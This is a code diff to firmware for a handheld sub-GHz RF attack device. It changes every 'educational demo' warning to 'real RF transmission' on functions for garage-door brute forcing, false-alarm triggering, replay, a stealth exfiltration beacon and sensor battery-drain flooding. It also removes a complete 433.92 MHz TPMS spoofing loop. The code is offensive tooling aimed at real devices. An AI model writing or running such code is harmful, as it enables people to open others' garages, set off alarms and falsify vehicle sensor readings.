@@ -97,7 +97,7 @@ void SensorBatteryDrainFlood() {
         return;
     }
 
-    displayWarning("DEMO EDUCACIONAL");
+    displayWarning("Transmissao RF real");
     delay(1500);
 
     drawMainBorderWithTitle("Sensor Drain Flood");
@@ -135,7 +135,7 @@ void SensorBatteryDrainFlood() {
 }
 
 void PredictiveGarageBrute() {
-    displayWarning("DEMO EDUCACIONAL");
+    displayWarning("Transmissao RF real");
     delay(1500);
     drawMainBorderWithTitle("Garage Brute");
     printSubtitle("Bruteforce P2262/Princeton");
@@ -184,7 +184,7 @@ void PredictiveGarageBrute() {
 }
 
 void StealthLowPowerExfilBeacon() {
-    displayWarning("DEMO EDUCACIONAL");
+    displayWarning("Transmissao RF real");
     delay(1500);
     drawMainBorderWithTitle("Stealth Beacon");
     printSubtitle("Exfil OOK c/ LowPower");
@@ -267,7 +267,7 @@ void MultiDeviceCoordinatedReplay() {
 
     if (selectedFiles.empty()) return;
 
-    displayWarning("DEMO EDUCACIONAL");
+    displayWarning("Transmissao RF real");
     delay(1500);
 
     drawMainBorderWithTitle("Replay em Curso");
@@ -291,7 +291,7 @@ void MultiDeviceCoordinatedReplay() {
 }
 
 void ProtocolFuzzerSmart() {
-    displayWarning("DEMO EDUCACIONAL");
+    displayWarning("Transmissao RF real");
     delay(1500);
     drawMainBorderWithTitle("Smart Fuzzer");
     printSubtitle("Fuzzing de bits");
@@ -374,39 +374,6 @@ void FalseAlarmTriggerLoop() {
         // Random delay to mimic human behavior or bypass simple debouncing
         int wait = random(500, 2000);
         delay(wait);
-    }
-}
-
-void TPMSSpoofChaos() {
-    displayWarning("DEMO EDUCACIONAL");
-    delay(1500);
-    drawMainBorderWithTitle("TPMS Spoof");
-    printSubtitle("Gerador de Caos");
-    padprintln("Freq: 433.92 MHz");
-    padprintln("Enviando pacotes falsos...");
-    padprintln("");
-    padprintln("Pressione [ESC] para sair.");
-
-    struct RfCodes tpmsFrame;
-    tpmsFrame.protocol = "Princeton";
-    tpmsFrame.frequency = 433920000;
-    tpmsFrame.Bit = 24;
-    tpmsFrame.te = 300;
-    tpmsFrame.preset = "FuriHalSubGhzPresetOok650Async";
-    uint32_t atkStart = millis();
-    while (millis() - atkStart < 300000) {
-        if (check(EscPress)) break;
-
-        uint32_t randomId = random(0x100000, 0xFFFFFF);
-        tpmsFrame.data = randomId;
-
-        tft.fillRect(10, tftHeight / 2 + 20, tftWidth - 20, 20, willyConfig.bgColor);
-        tft.setCursor(10, tftHeight / 2 + 20);
-        tft.print("ID: 0x");
-        tft.print(randomId, HEX);
-
-        sendRfCommand(tpmsFrame, true);
-        delay(random(1000, 3000));
     }
 }
 
@@ -504,8 +471,6 @@ void RollingCodeLearnerReplay() {
 }
 
 void SpectrumTargetLock() {
-    displayWarning("DEMO EDUCACIONAL");
-    delay(1500);
     drawMainBorderWithTitle("Spectrum Lock");
     printSubtitle("Busca de Pico");
     padprintln("Escaneando Banda 433MHz...");
